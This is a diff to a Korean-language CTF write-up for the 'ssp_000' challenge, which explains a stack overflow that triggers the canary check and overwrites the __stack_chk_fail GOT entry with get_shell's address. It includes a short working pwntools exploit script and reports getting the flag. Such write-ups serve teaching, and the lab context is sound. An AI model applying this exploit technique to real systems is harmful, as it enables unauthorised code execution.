@@ -17,10 +17,8 @@ updated: 2026-12-02
 PIE를 제외한 보호 기법들이 걸려있다.
 # Vuln
 buf = 0x40, 입력 길이 = 0x80으로 bof가 발생한다. <br>하지만 카나리를 우회할 수 있는 방법이 없기에 Partial RELRO 상태를 이용하여 GOT Overwrite가 가능하다.
-bof가 가능해 canary fail을 일으키고, 원하는 주소에 원하는 값을 넣을 수 있기에 
-<empty-block/>
+bof가 가능해 canary fail을 일으키고, 원하는 주소에 원하는 값을 넣을 수 있기에 __stack_chk_fail() 함수의 got에 get_shell() 함수 주소를 넣으면 익스가 가능하다.
 # Exploit
-<empty-block/>
 ```python
 from pwn import *
 
@@ -32,12 +30,13 @@ e = ELF('./ssp_000')
 
 p.sendline(b'A'*0x80)
 
-p.sendlineafter('Addr : ', str(e.got['__stack_chk_fail']))
-p.sendlineafter('Value : ', str(e.symbols['get_shell']))
+p.sendlineafter('Addr : ', str(e.got['__stack_chk_fail']).encode())
+p.sendlineafter('Value : ', str(e.symbols['get_shell']).encode())
 
 p.interactive()
 ```
-<empty-block/>
+따라서 canary fail할 수 있는 값을 buf에 넣어준 후, 입력값이 10진수 형태로 __stack_chk_fail() 함수 got에 get_shell 주소를 넣어서 코드를 실행하면
 ![](f203f8a640.png)
 플래그를 얻을 수 있다.
 # Notes
+주소 입력시에 서식 지정자에 맞게 짜야 한다.
